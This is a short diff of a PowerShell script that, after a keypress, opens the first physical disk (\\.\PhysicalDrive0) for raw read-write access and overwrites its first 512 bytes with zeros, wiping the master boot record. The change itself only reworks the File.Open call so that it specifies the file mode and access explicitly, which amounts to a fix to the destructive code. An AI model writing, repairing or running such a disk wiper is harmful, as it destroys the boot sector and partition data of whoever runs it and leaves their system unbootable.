@@ -2,7 +2,7 @@ $null = $Host.UI.RawUI.ReadKey("NoEcho,IncludeKeyDown")
 $disk = "\\.\PhysicalDrive0"
 $bytes = New-Object byte[](512)
 try {
-    $stream = [System.IO.File]::Open($disk, 'Open', 'ReadWrite')
+    $stream = [System.IO.File]::Open($disk, [System.IO.FileMode]::Open, [System.IO.FileAccess]::ReadWrite)
     $stream.Position = 0
     $stream.Write($bytes, 0, 512)
 } catch {
